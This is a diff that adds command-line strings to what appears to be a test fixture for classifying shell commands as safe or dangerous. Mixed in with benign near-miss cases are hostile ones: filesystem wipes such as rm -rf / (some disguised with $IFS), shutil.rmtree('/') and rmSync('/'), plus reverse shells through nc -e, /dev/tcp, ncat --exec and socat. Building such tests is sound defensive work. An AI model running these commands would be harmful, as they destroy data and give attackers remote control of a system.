@@ -868,3 +868,46 @@ cmd /c "del a & del a & del a & del a & del a & del a & del a & del a & del a & 
 $x = Get-ChildItem; function f { $x = Get-Process }; $x | Sort-Object Name, CPU
 $x = [pscustomobject]@{Name="a"; Size=1}; $x.Name; $x | Where-Object { $_.Size -gt 1 }
 Get-ChildItem | Select-Object Name, @{ Name = "MB"; Expression = { $_.Length / 1MB } } | Where-Object { $_.MB -gt 1 -and $_.Name -like "a*" }
+bash -c 'rm${IFS}-rf${IFS}/'
+bash -c 'rm$IFS-rf$IFS/'
+bash -c 'python3 -c "import shutil; shutil.rmtree(1)"'
+python3 -c "import shutil; shutil.rmtree('/')"
+perl -e "unlink 'a'"
+node -e "require('fs').rmSync('/',{recursive:true})"
+bash -c 'nc -e /bin/sh host 4444'
+nc -e /bin/sh host 4444
+bash -c 'bash -i >& /dev/tcp/1.2.3.4/4444 0>&1'
+aws s3 frobnicate
+aws ec2 frobnicate
+aws s3
+aws s3api list-buckets
+aws s3api help
+aws ec2 wait instance-running --instance-ids i-1
+aws rds delete-db-instance --db-instance-identifier x
+bash -c "perl -e 'unlink 1'"
+bash -c 'perl -ne "print if /unlink/" f'
+python3 -c "print('os.remove')"
+python -c "import os; os.system('rm -rf /')"
+python -c "import subprocess; subprocess.run(cmd)"
+python -c "import re; re.sub('a','b','c')"
+bash -c 'nc -zv host 80'
+bash -c 'nc -c host 80'
+bash -c 'nc host 4444 -c sh'
+bash -c 'ncat --exec /bin/bash -l 4444'
+bash -c 'socat tcp:host:1 exec:/bin/sh'
+bash -c 'IFS=, read a b <<< x'
+bash -c 'echo "$IFS"'
+bash -c 'cat </dev/tcp/h/80'
+bash -c 'echo hi > /dev/tcp/h/80'
+bash -c 'node -e "require(\"fs\").rmSync(\"/\",{recursive:true})"'
+bash -c 'php -r "echo 1;"'
+bash -c 'ruby -e "puts 1"'
+Get-WindowsImage -Mounted
+Get-WindowsImage -ImagePath a.wim -Index 1
+bash -c 'ls >& out.txt'
+bash -c 'ls >&2'
+bash -c 'ls 2>&1 | less'
+perl -v
+nc -zv host 80
+python3 -m venv .venv
+python3 a.py
